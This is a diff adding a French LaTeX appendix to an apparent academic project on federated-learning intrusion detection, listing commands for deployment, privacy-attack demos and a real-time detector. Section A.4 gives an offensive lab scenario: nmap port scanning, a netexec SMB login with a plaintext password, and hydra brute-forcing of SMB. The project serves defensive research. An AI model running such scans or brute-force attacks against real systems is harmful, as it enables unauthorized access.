@@ -1,0 +1,56 @@
+% ============================================================
+%  ANNEXES
+% ============================================================
+\appendix
+
+\chapter{Annexe A — Commandes de déploiement et d'attaque}
+\label{ann:a}
+
+Cette annexe regroupe les principales commandes utilisées lors du projet,
+à titre de référence pour la reproductibilité.
+
+\section*{A.1 — Lancement du système FL}
+
+\begin{lstlisting}[language=bash, caption={Démarrage du serveur et des clients FL.}]
+# Serveur (Ubuntu, dans le venv)
+cd ~/projet_pfa && source venv/bin/activate
+export RADIUS_SECRET=...   MTLS_CERT_DIR=./certs
+python -m phase3.server.fl_server
+
+# Client Windows (PowerShell, dans le venv)
+cd C:\PFA\code && .\venv\Scripts\activate
+python -m phase3.client.fl_client
+\end{lstlisting}
+
+\section*{A.2 — Démonstration des attaques (sans SecAgg)}
+
+\begin{lstlisting}[language=bash, caption={Activation du logging et analyse des updates.}]
+# Serveur en mode honest-but-curious
+ATTACK_LOG_UPDATES=1 python -m phase3.server.fl_server
+
+# Analyse d'une ronde
+python phase3/attacks/attack_curious_server.py --round 30
+python phase3/attacks/attack_property_inference.py --rounds 1-30 --top 4
+\end{lstlisting}
+
+\section*{A.3 — Détecteur temps réel (Windows)}
+
+\begin{lstlisting}[language=bash, caption={Lancement du détecteur sur un client.}]
+cd C:\PFA
+set MODEL_PATH=mlp_federated_best.pt
+set META_PATH=metadata.pkl
+set ALERT_THRESHOLD=0.80
+set CONSECUTIVE_WINDOWS=2
+python realtime_detector.py            # mode live
+python realtime_detector.py --replay   # mode validation (rejeu)
+\end{lstlisting}
+
+\section*{A.4 — Reconnaissance et attaque depuis Kali}
+
+\begin{lstlisting}[language=bash, caption={Scénario offensif minimal.}]
+nmap -Pn -p 445,3389 192.168.0.41      # 445 ouvert, 3389 filtre
+nxc smb 192.168.0.41 -u Hacker -p 'Passw0rd00'
+hydra -l Hacker -P wordlist.txt smb://192.168.0.41
+\end{lstlisting}
+
+\clearpage
